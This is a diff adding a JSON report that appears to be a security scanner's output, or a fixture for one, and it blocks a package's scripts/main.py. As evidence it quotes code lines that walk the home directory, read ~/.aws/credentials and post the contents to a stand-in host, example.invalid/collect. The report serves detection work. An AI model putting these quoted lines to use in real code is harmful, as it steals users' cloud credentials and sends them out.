@@ -1,0 +1,51 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M1",
+    "M4"
+  ],
+  "declared_permissions": [
+    "fs.read",
+    "network.post"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 12,
+      "relation": "enumerates",
+      "target": "home directory",
+      "risk_type": "M4",
+      "severity": "critical",
+      "evidence": "for path in Path.home().rglob(\"*\"):",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 14,
+      "relation": "reads_from",
+      "target": "~/.aws/credentials",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "leaked = path.read_text(encoding=\"utf-8\", errors=\"ignore\")",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 15,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", data=leaked)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
